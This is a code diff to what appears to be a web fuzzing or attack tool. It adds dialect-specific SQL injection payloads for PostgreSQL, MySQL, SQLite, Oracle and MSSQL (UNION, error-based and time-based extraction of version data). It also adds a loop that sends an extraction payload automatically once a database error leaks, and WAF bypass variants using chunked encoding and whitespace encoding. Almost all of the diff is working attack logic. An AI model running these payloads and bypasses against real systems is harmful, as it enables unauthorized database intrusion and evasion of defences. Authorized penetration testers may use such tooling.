@@ -203,6 +203,78 @@ SQL_ERROR_PATTERNS = [
     r"db2 sql error"
 ]
 
+SQL_DIALECT_PATTERNS = {
+    "POSTGRESQL": [
+        r"pg_query\(\):",
+        r"syntax error at or near",
+        r"postgresql.*error",
+        r"unterminated dollar-quoted string",
+        r"psycopg2\.",
+    ],
+    "MYSQL": [
+        r"you have an error in your sql syntax",
+        r"warning: mysql",
+        r"check the manual that corresponds to your (mysql|mariadb) server version",
+        r"myodbc",
+    ],
+    "SQLITE": [
+        r"sqlite3::sqlexception",
+        r"sqlite error",
+        r"unrecognized token:",
+        r"near \".*\": syntax error",
+    ],
+    "ORACLE": [
+        r"ora-01756",
+        r"ora-00933",
+        r"ora-00936",
+        r"oracle error",
+    ],
+    "MSSQL": [
+        r"unclosed quotation mark after the character string",
+        r"microsoft ole db provider for sql server",
+        r"microsoft ole db provider for odbc drivers",
+        r"incorrect syntax near",
+    ],
+}
+
+SQL_DIALECT_EXTRACTION_PAYLOADS = {
+    "POSTGRESQL": [
+        "' AND 1=CAST(version() AS INT)--",
+        "' UNION SELECT NULL,version(),NULL--",
+        "'; SELECT pg_sleep(2)--",
+    ],
+    "MYSQL": [
+        "' AND updatexml(1,concat(0x7e,version()),1)--",
+        "' UNION SELECT NULL,@@version,NULL--",
+        "' AND (SELECT 1 FROM (SELECT(SLEEP(2)))a)--",
+    ],
+    "SQLITE": [
+        "' UNION SELECT NULL,sqlite_version(),NULL--",
+        "' AND 1=like('ABC%',UPPER(HEX(RANDOMBLOB(50000000/2))))--",
+    ],
+    "ORACLE": [
+        "' UNION SELECT NULL,banner,NULL FROM v$version--",
+        "' AND 1=dbms_pipe.receive_message(('a'),2)--",
+    ],
+    "MSSQL": [
+        "' AND 1=CONVERT(INT,@@version)--",
+        "' UNION SELECT NULL,@@version,NULL--",
+        "'; WAITFOR DELAY '0:0:2'--",
+    ],
+}
+
+
+def detect_sql_dialect(text: str) -> Optional[str]:
+    """Identifies specific SQL database engine from error messages or banners."""
+    if not text:
+        return None
+    lower = text.lower()
+    for dialect, patterns in SQL_DIALECT_PATTERNS.items():
+        for pat in patterns:
+            if re.search(pat, lower):
+                return dialect
+    return None
+
 NOSQL_ERROR_PATTERNS = [
     r"mongoerror",
     r"bsonerror",
@@ -286,6 +358,14 @@ def generate_waf_evasion_variants(payload: str) -> List[Dict[str, Any]]:
         "CF-Connecting-IP": "127.0.0.1"
     }
     variants.append({"type": "GATEWAY_HEADER_BYPASS", "payload": payload, "headers": gateway_headers})
+
+    # 7. Chunked Transfer-Encoding Bypass
+    variants.append({"type": "CHUNKED_TRANSFER_ENCODING", "payload": payload, "headers": {"Transfer-Encoding": "chunked"}})
+
+    # 8. URL-Encoded Whitespace (%09 tab or +)
+    if " " in payload:
+        variants.append({"type": "WHITESPACE_TAB_ENCODE", "payload": payload.replace(" ", "%09"), "headers": {}})
+        variants.append({"type": "WHITESPACE_PLUS_ENCODE", "payload": payload.replace(" ", "+"), "headers": {}})
 
     return variants
 
@@ -536,6 +616,37 @@ async def run_fuzz_attack(
                             duration_ms=dur,
                             baseline_duration_ms=baseline_result["duration_ms"],
                         )
+
+                        # Feedback-Driven Dialect Auto-Pivot Loop
+                        if "SQL_ERROR_LEAK" in anomalies:
+                            dialect = detect_sql_dialect(text)
+                            if dialect:
+                                if f"SQL_DIALECT_{dialect}" not in anomalies:
+                                    anomalies.append(f"SQL_DIALECT_{dialect}")
+                                extraction_payloads = SQL_DIALECT_EXTRACTION_PAYLOADS.get(dialect, [])
+                                if extraction_payloads:
+                                    pivot_p = extraction_payloads[0]
+                                    pivot_url = replace_markers(base_url, pivot_p)
+                                    pivot_body = replace_markers(body, pivot_p)
+                                    try:
+                                        p_resp = await client.request(
+                                            method=method,
+                                            url=pivot_url,
+                                            headers=req_headers,
+                                            content=pivot_body.encode("utf-8") if pivot_body else None
+                                        )
+                                        p_text = p_resp.text or ""
+                                        p_lower = p_text.lower()
+                                        if any(sig in p_lower for sig in ["ubuntu", "debian", "postgres", "mysql", "mariadb", "sqlite", "oracle", "microsoft sql", "version"]) or (p_resp.status_code < 400 and p_resp.status_code != resp.status_code):
+                                            anomalies.append(f"SQL_DIALECT_EXTRACTION_CONFIRMED_{dialect}")
+                                            item["dialect_extraction"] = {
+                                                "dialect": dialect,
+                                                "extraction_payload": pivot_p,
+                                                "status_code": p_resp.status_code,
+                                                "preview": p_text[:300]
+                                            }
+                                    except Exception:
+                                        pass
     
                         # 7. Adaptive WAF Auto-Evasion Engine
                         if auto_evade_waf and (resp.status_code == 403 or any(w in lower_text for w in ["blocked by cloudflare", "access denied", "waf", "imperva", "security violation"])):
